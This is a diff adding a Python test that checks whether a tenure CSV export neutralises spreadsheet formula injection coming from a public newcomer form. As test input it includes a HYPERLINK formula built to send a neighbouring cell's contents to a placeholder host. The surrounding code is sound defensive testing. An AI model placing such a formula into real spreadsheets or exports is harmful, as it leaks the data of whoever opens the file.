@@ -114,3 +114,16 @@ async def test_the_export_has_one_line_per_tenure_with_raw_dates():
         "status": "PhD", "employer": "CNRS", "team": "Theory",
         "start_date": "2022-10-01", "end_date": "",
     }
+
+
+async def test_the_export_defuses_spreadsheet_formulas():
+    """SEC-6 (review 2026-12-14): a name typed on the public newcomer form
+    lands in this CSV; Excel and LibreOffice run a cell starting with = + - @."""
+    person = await _person("formula@test.com", '=HYPERLINK("https://x/?"&C2,"click")')
+    await add_tenure(person.id, "+PhD", "@CNRS", date(2022, 10, 1), team="-Theory", actor=SYSTEM_ACTOR)
+
+    row = next(csv.DictReader(io.StringIO(await tenures_csv(actor=SYSTEM_ACTOR))))
+
+    assert row["name"] == '\'=HYPERLINK("https://x/?"&C2,"click")'
+    assert (row["status"], row["employer"], row["team"]) == ("'+PhD", "'@CNRS", "'-Theory")
+    assert row["start_date"] == "2022-10-01"
